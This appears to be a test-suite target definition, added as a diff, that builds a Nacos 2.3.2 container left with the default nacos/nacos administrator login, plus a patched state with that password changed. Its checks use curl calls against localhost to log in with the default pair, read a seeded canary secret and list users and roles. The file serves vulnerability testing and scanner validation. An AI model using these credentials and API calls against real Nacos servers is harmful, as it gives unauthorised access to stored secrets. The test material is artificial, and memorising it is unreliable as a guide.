@@ -1,0 +1,182 @@
+apiVersion: vulnsuite/v1
+kind: Target
+
+metadata:
+  id: nacos-default-login
+  summary: >-
+    Nacos with authentication enabled and a private token signing key, but
+    whose built-in administrator still has the password the initial schema
+    ships, nacos / nacos. Releases before 2.4 create that account on first
+    start and never ask for a new password, so anyone who reaches port 8848
+    logs in with the well-known pair as global administrator: every
+    configuration entry (which usually holds database passwords and API keys
+    for the services behind it), the service registry, namespaces, users and
+    roles (CWE-1392). The patched state is the same image with the password of
+    the nacos account changed through the user API, nothing else. Verified
+    benignly by logging in and reading one seeded configuration entry, the
+    user list and the role list.
+  vuln_refs: [VS-MISCONF-NACOS-DEFAULT-LOGIN]
+  cwe: [CWE-1392]
+  severity: critical
+  class: [misconfig, default-login]
+  tags: [nacos, alibaba, java, service-discovery, config-center, default-credentials, misconfiguration, config-axis, multi-arch]
+  references:
+    - https://nacos.io/en-us/docs/v2/guide/user/auth.html
+    - https://nacos.io/en-us/docs/v2/guide/admin/console-guide.html
+    - https://github.com/alibaba/nacos/blob/2.3.2/distribution/conf/derby-schema.sql
+    - https://github.com/alibaba/nacos/releases/tag/2.4.0
+    - https://hub.docker.com/r/nacos/nacos-server
+    - https://cwe.mitre.org/data/definitions/1392.html
+  maintainer: ruzfi
+  added: "2026-12-25"
+  fidelity: real
+  detection: scanner
+  detected_by: ["nuclei:nacos-default-login"]
+  verified_on:
+    date: "2026-12-25"
+    vulnsuite: v0.9.4
+    host: linux/arm64
+    states: [vulnerable, patched]
+
+requires:
+  arch: [amd64, arm64]
+
+base:
+  kind: image
+  image: nacos/nacos-server:v2.3.2-slim
+  digest: sha256:cca69ab12348b43d95c9b2c1d8d31d5a8d56e634ed4232a510423a9346090a70
+
+service:
+  ports:
+    - { container: 8848, protocol: http }
+  environment:
+    MODE: standalone
+    NACOS_AUTH_ENABLE: "true"
+    NACOS_AUTH_TOKEN: dnMtbmFjb3MtZGVmYXVsdC1sb2dpbi10b2tlbi1zaWduaW5nLWtleS03Z1I0Zk4yeExxOUtkNUJtOFd0Mw==
+    NACOS_AUTH_IDENTITY_KEY: vs-server-identity
+    NACOS_AUTH_IDENTITY_VALUE: vs-9Kd5Bm8Wt3Lq7gR4fN2x
+    JVM_XMS: 256m
+    JVM_XMX: 512m
+    JVM_XMN: 128m
+  healthcheck:
+    http: { path: /nacos/v1/console/health/readiness, status: 200 }
+    timeout: 300s
+
+states:
+  vulnerable:
+    seed:
+      - run: |
+          set -e
+          curl -fsS -m 20 -d 'dataId=vs-canary.properties&group=DEFAULT_GROUP&type=properties&content=spring.datasource.password%3Dvs-canary-5f1c9a7e2b&username=nacos&password=nacos' http://127.0.0.1:8848/nacos/v1/cs/configs | grep -qx true
+    verify:
+      - http:
+          path: /nacos/v1/console/server/state
+          status: 200
+          body_matches: '"auth_enabled":"true"[\s\S]*"startup_mode":"standalone"[\s\S]*"version":"2\.3\.2"'
+      - http:
+          path: "/nacos/v1/cs/configs?dataId=vs-canary.properties&group=DEFAULT_GROUP"
+          status: 403
+          body_matches: '"message":"user not found!"'
+          body_absent: vs-canary-5f1c9a7e2b
+      - http:
+          path: "/nacos/v1/cs/configs?dataId=vs-canary.properties&group=DEFAULT_GROUP&username=nacos&password=vs-wrong"
+          status: 403
+          body_matches: '"message":"user not found!"'
+          body_absent: vs-canary-5f1c9a7e2b
+      - http:
+          method: POST
+          path: /nacos/v1/auth/login
+          headers: { Content-Type: application/x-www-form-urlencoded }
+          body: "username=nacos&password=nacos"
+          status: 200
+          body_matches: '^\{"accessToken":"[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+","tokenTtl":\d+,"globalAdmin":true,"username":"nacos"\}$'
+      - http:
+          path: "/nacos/v1/cs/configs?dataId=vs-canary.properties&group=DEFAULT_GROUP&username=nacos&password=nacos"
+          status: 200
+          body_matches: '^spring\.datasource\.password=vs-canary-5f1c9a7e2b$'
+      - http:
+          path: "/nacos/v1/auth/users?pageNo=1&pageSize=9&search=accurate&username=nacos&password=nacos"
+          status: 200
+          body_matches: '"pageItems":\[\{"username":"nacos","password":"\$2a\$10\$[./A-Za-z0-9]{53}"\}\]'
+      - http:
+          path: "/nacos/v1/auth/roles?pageNo=1&pageSize=9&search=accurate&username=nacos&password=nacos"
+          status: 200
+          body_matches: '"pageItems":\[\{"role":"ROLE_ADMIN","username":"nacos"\}\]'
+      - exec:
+          run: |
+            b=http://127.0.0.1:8848/nacos/v1
+            r="$(curl -s -m 20 -d 'username=nacos&password=nacos' "$b/auth/login")"
+            t="$(printf '%s' "$r" | sed -n 's/.*"accessToken":"\([^"]*\)".*/\1/p')"
+            if [ -z "$t" ]; then echo "login nacos/nacos: refused: $r"; exit 0; fi
+            echo "login nacos/nacos: token issued"
+            echo "config without token: $(curl -s -m 20 -o /dev/null -w '%{http_code}' "$b/cs/configs?dataId=vs-canary.properties&group=DEFAULT_GROUP")"
+            echo "config with token: $(curl -s -m 20 "$b/cs/configs?dataId=vs-canary.properties&group=DEFAULT_GROUP&accessToken=$t")"
+            echo "users with token: $(curl -s -m 20 "$b/auth/users?pageNo=1&pageSize=9&search=accurate&accessToken=$t" | sed 's/"password":"[^"]*"/"password":"(hash)"/g')"
+          expect_exit: 0
+          timeout: 60
+          stdout_matches: '^login nacos/nacos: token issued\nconfig without token: 403\nconfig with token: spring\.datasource\.password=vs-canary-5f1c9a7e2b\nusers with token: \{"totalCount":1,"pageNumber":1,"pagesAvailable":1,"pageItems":\[\{"username":"nacos","password":"\(hash\)"\}\]\}\n$'
+  patched:
+    seed:
+      - run: |
+          set -e
+          b=http://127.0.0.1:8848/nacos/v1
+          curl -fsS -m 20 -d 'dataId=vs-canary.properties&group=DEFAULT_GROUP&type=properties&content=spring.datasource.password%3Dvs-canary-5f1c9a7e2b&username=nacos&password=nacos' "$b/cs/configs" | grep -qx true
+          t="$(curl -fsS -m 20 -d 'username=nacos&password=nacos' "$b/auth/login" | sed -n 's/.*"accessToken":"\([^"]*\)".*/\1/p')"
+          test -n "$t"
+          curl -fsS -m 20 -X PUT -d 'username=nacos&newPassword=Vs-7gR4fN2xLq9Kd5Bm8Wt3' "$b/auth/users?accessToken=$t" | grep -q 'update user ok!'
+    verify:
+      - http:
+          path: /nacos/v1/console/server/state
+          status: 200
+          body_matches: '"auth_enabled":"true"[\s\S]*"startup_mode":"standalone"[\s\S]*"version":"2\.3\.2"'
+      - http:
+          path: "/nacos/v1/cs/configs?dataId=vs-canary.properties&group=DEFAULT_GROUP"
+          status: 403
+          body_matches: '"message":"user not found!"'
+          body_absent: vs-canary-5f1c9a7e2b
+      - http:
+          method: POST
+          path: /nacos/v1/auth/login
+          headers: { Content-Type: application/x-www-form-urlencoded }
+          body: "username=nacos&password=nacos"
+          status: 403
+          body_matches: '^user not found!$'
+          body_absent: accessToken
+      - http:
+          path: "/nacos/v1/cs/configs?dataId=vs-canary.properties&group=DEFAULT_GROUP&username=nacos&password=nacos"
+          status: 403
+          body_matches: '"message":"user not found!"'
+          body_absent: vs-canary-5f1c9a7e2b
+      - http:
+          path: "/nacos/v1/auth/users?pageNo=1&pageSize=9&search=accurate&username=nacos&password=nacos"
+          status: 403
+          body_matches: '"message":"user not found!"'
+          body_absent: pageItems
+      - http:
+          method: POST
+          path: /nacos/v1/auth/login
+          headers: { Content-Type: application/x-www-form-urlencoded }
+          body: "username=nacos&password=Vs-7gR4fN2xLq9Kd5Bm8Wt3"
+          status: 200
+          body_matches: '^\{"accessToken":"[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+","tokenTtl":\d+,"globalAdmin":true,"username":"nacos"\}$'
+      - http:
+          path: "/nacos/v1/cs/configs?dataId=vs-canary.properties&group=DEFAULT_GROUP&username=nacos&password=Vs-7gR4fN2xLq9Kd5Bm8Wt3"
+          status: 200
+          body_matches: '^spring\.datasource\.password=vs-canary-5f1c9a7e2b$'
+      - http:
+          path: "/nacos/v1/auth/roles?pageNo=1&pageSize=9&search=accurate&username=nacos&password=Vs-7gR4fN2xLq9Kd5Bm8Wt3"
+          status: 200
+          body_matches: '"pageItems":\[\{"role":"ROLE_ADMIN","username":"nacos"\}\]'
+      - exec:
+          run: |
+            b=http://127.0.0.1:8848/nacos/v1
+            r="$(curl -s -m 20 -d 'username=nacos&password=nacos' "$b/auth/login")"
+            t="$(printf '%s' "$r" | sed -n 's/.*"accessToken":"\([^"]*\)".*/\1/p')"
+            if [ -z "$t" ]; then echo "login nacos/nacos: refused: $r"; exit 0; fi
+            echo "login nacos/nacos: token issued"
+            echo "config without token: $(curl -s -m 20 -o /dev/null -w '%{http_code}' "$b/cs/configs?dataId=vs-canary.properties&group=DEFAULT_GROUP")"
+            echo "config with token: $(curl -s -m 20 "$b/cs/configs?dataId=vs-canary.properties&group=DEFAULT_GROUP&accessToken=$t")"
+            echo "users with token: $(curl -s -m 20 "$b/auth/users?pageNo=1&pageSize=9&search=accurate&accessToken=$t" | sed 's/"password":"[^"]*"/"password":"(hash)"/g')"
+          expect_exit: 0
+          timeout: 60
+          stdout_matches: '^login nacos/nacos: refused: user not found!\n$'
